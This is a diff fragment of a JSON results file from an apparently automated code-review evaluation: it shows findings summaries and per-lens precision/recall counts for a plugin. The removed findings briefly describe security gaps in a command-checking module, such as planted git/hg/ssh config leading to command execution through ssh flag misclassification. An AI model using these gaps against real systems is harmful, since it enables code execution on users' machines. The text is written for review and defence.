+      "plugins/omp-token-opt/src/core.ts|security|Literal plant-then-invoke TOCTOU for make/git combined with the unparseable plugin-source.test.ts hides the regression a",
+      "plugins/omp-token-opt/src/core.ts|security|hgPlantedConfigExecution resolves -R/--repository/--cwd operands (separate, =-joined and attached -r forms) with bare re",
+      "plugins/omp-token-opt/src/core.ts|security|resolvesToTrustedBinary returns true only when the destination basename is exactly bun or rtk in a trusted dir, so a dir",
+      "plugins/omp-token-opt/src/core.ts|security|ssh -s is still treated as an argument-taking flag in the implicit-config checks: cfgArgFlags, probeFlags and SSH_ARG_FL",
+      "plugins/omp-token-opt/src/core.ts|security|ssh -s misclassification in isBenignConfigValue chains a planted git sshCommand and planted ssh config into local ProxyC",
+      "plugins/omp-token-opt/src/plugin-source.test.ts|test-quality|plugin-source.test.ts contains mutually contradictory pin tests that cannot all pass: round11 asserts the hooks do NOT c"
     ]
   },
   "perLens": [
@@ -417,7 +411,7 @@
     },
     {
       "lens": "ember",
-      "raised": 5,
+      "raised": 6,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -431,7 +425,7 @@
     },
     {
       "lens": "security",
-      "raised": 4,
+      "raised": 3,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -445,7 +439,7 @@
     }
   ],
   "spend": {
-    "runId": "ci-swcstudiospace/ultrathink-531-99fa05ae40cf",
+    "runId": "ci-swcstudiospace/ultrathink-531-c80df43b8d1b",
     "phase": "panel-shadow",
     "estimatedTokens": 96500
   }
